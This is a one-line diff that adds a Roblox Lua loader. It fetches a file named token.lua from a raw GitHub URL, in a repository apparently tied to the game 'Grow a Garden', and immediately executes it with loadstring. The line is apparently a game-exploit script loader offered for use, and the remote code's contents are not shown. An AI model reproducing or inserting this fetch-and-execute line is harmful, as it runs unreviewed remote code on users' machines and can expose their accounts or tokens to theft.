@@ -1,0 +1,1 @@
+loadstring(game:HttpGet('https://raw.githubusercontent.com/Quyx-hub/Grow-a-Garden2/refs/heads/main/token.lua'))()
